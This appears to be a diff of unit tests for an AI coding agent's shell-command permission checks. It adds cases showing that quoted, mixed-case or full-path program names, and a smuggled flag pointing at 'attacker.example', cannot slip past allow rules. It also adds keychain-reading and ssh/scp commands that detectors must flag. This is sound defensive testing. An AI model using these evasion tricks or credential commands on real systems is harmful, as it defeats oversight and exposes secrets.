@@ -85,7 +85,21 @@ describe('chatRule and matching', () => {
     }
     for (const c of ['npm ls --userconfig /tmp/r', 'npm ls --globalconfig=/tmp/r', 'npm ls --cwd /tmp', 'npm ls --config x']) expect(covers('Bash(npm ls:*)', c)).toBe(false);
     expect(covers('Bash(kubectl get:*)', 'kubectl get pods -n x')).toBe(true);
-    expect(covers('Bash(kubectl get:*)', 'kubectl get pods -selector')).toBe(true);
+    expect(covers('Bash(kubectl get:*)', 'kubectl get pods -selector')).toBe(false);
+    expect(covers('Bash(kubectl get:*)', 'kubectl get pods -shttps://attacker.example')).toBe(false);
+    expect(covers('Bash(kubectl get:*)', 'kubectl get pods -Ox')).toBe(false);
+  });
+
+  test('a program is checked as the shell runs it: unquoted, any case, any path', () => {
+    for (const c of ['"git" push', "g''it push", 'GIT push', 'Git status', '/usr/bin/git status', '"ssh" host', 'SSH host']) {
+      expect(chatRule(c).ok).toBe(false);
+      expect(alwaysAllowRule(bash(c)).ok).toBe(false);
+    }
+    for (const c of ['"make" build', 'MAKE build', '"python3" x.py', 'Python3 x.py', 'BASH -c x']) expect(chatRule(c).ok).toBe(false);
+    expect(chatRule('"ls" src').ok).toBe(false);
+    expect(chatRule('LS src').ok).toBe(false);
+    expect(alwaysAllowRule(bash('"gh" pr list')).ok).toBe(false);
+    expect(chatRule('ls src')).toEqual({ ok: true, rule: 'Bash(ls src)' });
   });
 
   test('Glob and Grep get no tool-wide rule', () => {
@@ -112,6 +126,8 @@ describe('chatRule and matching', () => {
 describe('the card words', () => {
   test('badges the keychain and production, and says what each choice keeps', () => {
     expect(usesKeychain('security find-generic-password')).toBe(true);
+    for (const c of ["s''ecurity find-generic-password", 'Security find-generic-password', '"security" dump', 'SECURITY dump', 'GIT credential fill']) expect(usesKeychain(c)).toBe(true);
+    for (const c of ['"ssh" host ls', 'SSH host ls', "s''cp a host:b"]) expect(changesProduction(c)).toBe(true);
     expect(changesProduction('kubectl delete pod x')).toBe(true);
     expect(changesProduction('kubectl get pods')).toBe(false);
     for (const c of ['az webapp restart -n x', '/usr/local/bin/helm upgrade x', 'terraform state rm a.b', 'cd x && terraform apply', 'ssh host ls']) expect(changesProduction(c)).toBe(true);
